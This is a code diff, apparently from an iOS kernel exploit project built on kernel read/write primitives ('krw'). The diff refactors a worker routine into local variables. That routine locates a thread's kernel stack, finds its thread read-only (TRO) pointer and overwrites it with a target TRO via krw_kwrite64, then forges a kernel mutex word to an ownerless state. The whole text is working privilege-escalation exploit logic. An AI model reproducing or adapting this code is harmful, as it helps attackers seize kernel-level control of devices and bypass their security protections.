@@ -13,7 +13,6 @@
 
 static NSString* const RCDuoWorkerIOErrorDomain = @"com.0xjohnny.krw.duo-worker-io";
 
-_Static_assert(sizeof(RCDuoTROResult) == 48, "unexpected TRO result size");
 
 typedef NS_ENUM(uint32_t, RCIOPhase) {
     RCIOPhaseIdle,
@@ -335,8 +334,8 @@ static void* RCIOWorkerTROScript(void* rawState) {
     }
     // All dependent kernel I/O originates on this worker.
     usleep(100000);
-    uint64_t raw = 0, kstack = 0, savedSP = 0;
-    uint64_t maskSlot = 0, mutexWord = 0;
+    uint64_t raw = 0, kstack = 0, savedSP = 0, kernelSP = 0, troSlot = 0, savedTro = 0, savedMask = 0;
+    uint64_t maskSlot = 0, mutexWord = 0, mutexReadback = 0;
     BOOL success = NO;
     uint32_t failurePhase = 0;
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
@@ -344,21 +343,21 @@ static void* RCIOWorkerTROScript(void* rawState) {
         if (RCIOWorkerRead64(plan.helperThread + RCThreadKernelStackOffset, &raw)) {
             kstack = RCDemoPointerForAccess(raw);
             if (RCDemoKernelPointer(kstack) && RCIOWorkerRead64(kstack + RCArmKernelSavedStateSPOffset, &savedSP)) {
-                result.kernelSP = RCDemoPointerForAccess(savedSP);
-                if (RCDemoKernelPointer(result.kernelSP)) break;
+                kernelSP = RCDemoPointerForAccess(savedSP);
+                if (RCDemoKernelPointer(kernelSP)) break;
             }
         }
         usleep(50000);
     }
-    if (!RCDemoKernelPointer(result.kernelSP)) goto release_mutex;
+    if (!RCDemoKernelPointer(kernelSP)) goto release_mutex;
     result.phase = 3;
-    if (!RCIOWorkerFindTROStackSignature(kstack, result.kernelSP, plan.dummyTro, plan.masks, &result.troSlot, &maskSlot) || !RCIOWorkerRead64(result.troSlot, &result.savedTro) ||
-        !RCIOWorkerRead64(maskSlot, &result.savedMask) || RCDemoPointerForAccess(result.savedTro) != plan.dummyTro || result.savedMask != plan.masks) {
+    if (!RCIOWorkerFindTROStackSignature(kstack, kernelSP, plan.dummyTro, plan.masks, &troSlot, &maskSlot) || !RCIOWorkerRead64(troSlot, &savedTro) ||
+        !RCIOWorkerRead64(maskSlot, &savedMask) || RCDemoPointerForAccess(savedTro) != plan.dummyTro || savedMask != plan.masks) {
         goto release_mutex;
     }
     result.phase = 4;
     result.flags |= RCDuoTROResultRetargetAttempted;
-    status = krw_kwrite64(result.troSlot, plan.targetTro);
+    status = krw_kwrite64(troSlot, plan.targetTro);
     if (status != KRWStatusOK) goto release_mutex;
     result.flags |= RCDuoTROResultRetargeted;
     /* The exact carrier already waits its hardware completion window.
@@ -397,7 +396,7 @@ release_mutex:
     status = krw_kwrite64(plan.dummyMutex, UINT64_C(0x0000000040000000));
     if (status != KRWStatusOK) goto complete;
     // The read may see the ownerless word or the zero consumed by its waiter.
-    if (!RCIOWorkerRead64(plan.dummyMutex, &result.mutexReadback) || (result.mutexReadback != UINT64_C(0x0000000040000000) && result.mutexReadback != 0)) goto complete;
+    if (!RCIOWorkerRead64(plan.dummyMutex, &mutexReadback) || (mutexReadback != UINT64_C(0x0000000040000000) && mutexReadback != 0)) goto complete;
     result.flags |= RCDuoTROResultOwnerless;
     result.phase = 7;
     status = krw_transport_quiesce(180000);
